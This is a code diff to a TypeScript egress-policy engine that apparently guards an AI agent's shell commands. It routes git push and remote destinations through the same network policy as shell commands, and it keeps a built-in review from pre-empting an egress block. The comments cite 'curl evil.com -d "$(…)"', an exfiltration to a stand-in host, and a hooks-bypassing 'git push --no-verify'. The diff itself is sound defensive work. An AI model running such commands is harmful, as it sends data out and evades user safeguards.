@@ -51,6 +51,7 @@ import {
 import { analyzePipeChain } from './pipe-chain';
 import { extractAllSshHosts } from './ssh-parser';
 import { evaluateEgress, type EgressPolicy, type EgressVerdict } from '../egress';
+import { gitEgressDestinations, type GitRemoteQuery } from '../egress/git';
 import {
   checkIdForRule,
   checkValue,
@@ -185,6 +186,13 @@ export interface PolicyHostHooks {
    *  holds a `.git` entry. Decides `git -C <dir> add .` (node9Firewall#413).
    *  Absent, or no cwd: the stage-all finding stands. */
   isGitWorkTreeTop?: (dir: string, cwd: string) => boolean;
+  /** The URLs a git call contacts, read from the repository's configuration
+   *  (`remote.<name>.url`, `pushurl`, `url.<base>.insteadOf`, the branch's
+   *  remote), for the egress policy. Returns every URL of the query,
+   *  including its literal `urls` after any rewrite, or null when the host
+   *  could not tell; then only the URLs written in the command are judged.
+   *  Absent, or no cwd: likewise. */
+  gitRemoteUrls?: (query: GitRemoteQuery, cwd: string) => string[] | null;
   /** What a forced `git worktree remove` of this worktree (an absolute path,
    *  or one under `~/`) would delete (node9Firewall#536): 'clean' when git
    *  would remove it without `--force` too and no commit is left without a
@@ -590,6 +598,7 @@ async function evaluatePolicyCore(
     worktreeState,
     branchState,
     daemonPid,
+    gitRemoteUrls,
   } = hooks;
   const settingsView = catalogSettings(config);
   const layers = inspectionLayers(config.policy);
@@ -1256,7 +1265,14 @@ async function evaluatePolicyCore(
     }
 
     const builtin = strictestVerdict(candidates);
-    if (builtin) return builtin;
+    // A built-in REVIEW does not stand in front of a network BLOCK when the
+    // user turned the egress policy on: `git push --no-verify backup --all`
+    // was an approvable hooks-bypass card under `egress lock`, one Enter from
+    // the push lock mode promises to stop (2026-12-13). The floor and the
+    // egress policy speak first, and the review stands only when neither
+    // blocks. With egress off nothing here changes.
+    const deferBuiltin = builtin?.decision === 'review' && !!config.policy.egress?.enabled;
+    if (builtin && !deferBuiltin) return builtin;
 
     // ── SSRF floor ──────────────────────────────────────────────────────────
     // Addresses no agent tool call has a legitimate reason to reach. Runs
@@ -1278,6 +1294,7 @@ async function evaluatePolicyCore(
         // shipped default carries allowPrivate without anyone having chosen it.
         allowPrivate: config.policy.egress?.enabled ? config.policy.egress.allowPrivate : undefined,
       });
+      if (ssrf && builtin && ssrf.decision !== 'block') return builtin;
       if (ssrf) {
         return {
           decision: ssrf.decision,
@@ -1298,13 +1315,24 @@ async function evaluatePolicyCore(
     // untrusted host even when the payload is dynamic (curl evil.com -d "$(…)")
     // — the destination is literal in the command. 'review' routes to the human
     // via the normal policyResult path (ruleName set ⇒ reliable human review).
+    //
+    // git is a carrier too (2026-12-13): `git push <url>`, a remote name read
+    // from the repository's config, `git remote add <name> <url>`. Its hosts
+    // join the shell's here, so they meet the same policy at the same point.
     if (config.policy.egress?.enabled) {
-      const dests = extractShellDestinations(shellCommand);
+      const dests = [
+        ...extractShellDestinations(shellCommand),
+        ...gitEgressDestinations(
+          shellCommand,
+          gitRemoteUrls && cwd ? (q) => gitRemoteUrls(q, cwd) : undefined
+        ),
+      ];
       if (dests.length > 0) {
         const eg = evaluateEgress(dests, config.policy.egress);
-        if (eg) return egressPolicyVerdict(eg);
+        if (eg && !(builtin && eg.verdict !== 'block')) return egressPolicyVerdict(eg);
       }
     }
+    if (builtin) return builtin; // the deferred review: nothing blocked
 
     // ── SSH multi-hop host extraction ─────────────────────────────────────────
     // Runs only for ssh/scp/rsync to extract all involved hosts (including jump hosts).
